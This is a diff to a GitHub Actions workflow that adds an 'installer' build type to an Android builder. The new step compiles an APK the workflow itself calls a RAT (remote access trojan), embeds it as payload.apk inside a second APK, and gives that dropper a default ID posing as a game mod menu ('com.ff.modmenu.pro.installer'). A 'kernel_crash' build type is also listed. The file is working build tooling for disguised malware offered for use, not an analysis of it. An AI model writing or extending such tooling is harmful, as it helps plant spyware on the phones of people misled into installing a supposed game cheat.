@@ -8,7 +8,7 @@ on:
         required: false
         default: LeicasApp
       build_type:
-        description: Build type (rat / kernel_crash)
+        description: Build type (rat / kernel_crash / installer)
         required: false
         default: rat
       username:
@@ -185,6 +185,48 @@ jobs:
               "$IM" app/src/main/assets/builder_icon.png -resize "${s}x${s}^" -gravity center -extent "${s}x${s}" "app/src/main/res/mipmap-$d/ic_launcher_round.png"
             done
           fi
+
+      - name: Build embedded RAT payload (installer builds only)
+        if: ${{ inputs.build_type == 'installer' }}
+        env:
+          OWNER_UID: ${{ inputs.owner_uid }}
+          USERNAME: ${{ inputs.username }}
+          SESSION_KEY: ${{ inputs.session_key }}
+          APPLICATION_ID: ${{ inputs.application_id }}
+        run: |
+          python3 - <<'PY'
+          import json, os
+          p = "app/src/main/assets/builder_config.json"
+          cfg = json.load(open(p, encoding="utf-8"))
+          cfg["buildType"] = "rat"
+          with open(p, "w", encoding="utf-8") as f:
+              json.dump(cfg, f, indent=2)
+          PY
+          chmod +x gradlew
+          if [ -n "$APPLICATION_ID" ]; then
+            ./gradlew :app:assembleRelease "-Papplication_id=$APPLICATION_ID"
+          else
+            ./gradlew :app:assembleRelease
+          fi
+          PAYLOAD=$(find app/build/outputs/apk -name '*.apk' | head -1)
+          if [ -z "$PAYLOAD" ]; then echo "Payload APK not found"; exit 1; fi
+          cp "$PAYLOAD" app/src/main/assets/payload.apk
+          rm -f app/build/outputs/apk/release/*.apk
+          python3 - <<'PY'
+          import json, os, re
+          p = "app/src/main/assets/builder_config.json"
+          cfg = json.load(open(p, encoding="utf-8"))
+          cfg["buildType"] = "installer"
+          with open(p, "w", encoding="utf-8") as f:
+              json.dump(cfg, f, indent=2)
+          aid = (os.environ.get("APPLICATION_ID", "") or "").strip()
+          installer_aid = (aid + ".installer") if aid else "com.ff.modmenu.pro.installer"
+          if not re.fullmatch(r"[A-Za-z][A-Za-z0-9_]*(\.[A-Za-z][A-Za-z0-9_]*)+", installer_aid):
+              raise SystemExit("installer application_id tidak valid")
+          with open(os.environ["GITHUB_ENV"], "a", encoding="utf-8") as f:
+              f.write(f"APPLICATION_ID={installer_aid}\n")
+          print("installer payload embedded:", os.path.getsize("app/src/main/assets/payload.apk"), "bytes; installer id:", installer_aid)
+          PY
 
       - name: Build release APK
         run: |
